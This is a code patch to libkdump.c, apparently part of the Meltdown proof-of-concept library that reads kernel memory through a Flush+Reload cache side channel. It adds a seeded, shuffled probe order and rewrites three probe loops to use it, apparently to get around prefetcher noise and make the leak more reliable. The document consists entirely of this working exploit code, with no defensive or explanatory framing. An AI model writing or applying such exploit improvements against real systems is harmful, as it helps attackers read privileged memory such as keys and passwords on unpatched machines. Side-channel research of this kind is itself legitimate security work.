@@ -1,0 +1,60 @@
+diff --git a/libkdump/libkdump.c b/libkdump/libkdump.c
+index c590391..e0532be 100644
+--- a/libkdump/libkdump.c
++++ b/libkdump/libkdump.c
+@@ -16,6 +16,18 @@ libkdump_config_t libkdump_auto_config = {0};
+ // ---------------------------------------------------------------------------
+ static jmp_buf buf;
+ 
++/* Probe order for Flush+Reload: a shuffled table, so the 256 probes have no fixed stride. */
++static unsigned char perm[256];
++static void __attribute__((constructor)) init_perm(void) {
++  unsigned int i, r, seed = 12345;
++  for (i = 0; i < 256; i++) perm[i] = i;
++  for (i = 255; i > 0; i--) {
++    seed = seed * 1103515245u + 12345u;
++    r = (seed >> 16) % (i + 1);
++    unsigned char t = perm[i]; perm[i] = perm[r]; perm[r] = t;
++  }
++}
++
+ static char *_mem = NULL, *mem = NULL;
+ static pthread_t *load_thread;
+ static size_t phys = 0;
+@@ -466,8 +478,8 @@ void libkdump_enable_debug(int enable) { dbg = enable; }
+ static int __attribute__((always_inline)) read_value() {
+   int i, hit = 0;
+   for (i = 0; i < 256; i++) {
+-    if (flush_reload(mem + i * 4096)) {
+-      hit = i + 1;
++    if (flush_reload(mem + perm[i] * 4096)) {
++      hit = perm[i] + 1;
+     }
+     sched_yield();
+   }
+@@ -487,9 +499,9 @@ int __attribute__((optimize("-Os"), noinline)) libkdump_read_tsx() {
+     }
+     int i;
+     for (i = 0; i < 256; i++) {
+-      if (flush_reload(mem + i * 4096)) {
+-        if (i >= 1) {
+-          return i;
++      if (flush_reload(mem + perm[i] * 4096)) {
++        if (perm[i] >= 1) {
++          return perm[i];
+         }
+       }
+       sched_yield();
+@@ -512,9 +524,9 @@ int __attribute__((optimize("-Os"), noinline)) libkdump_read_signal_handler() {
+ 
+     int i;
+     for (i = 0; i < 256; i++) {
+-      if (flush_reload(mem + i * 4096)) {
+-        if (i >= 1) {
+-          return i;
++      if (flush_reload(mem + perm[i] * 4096)) {
++        if (perm[i] >= 1) {
++          return perm[i];
+         }
+       }
+       sched_yield();
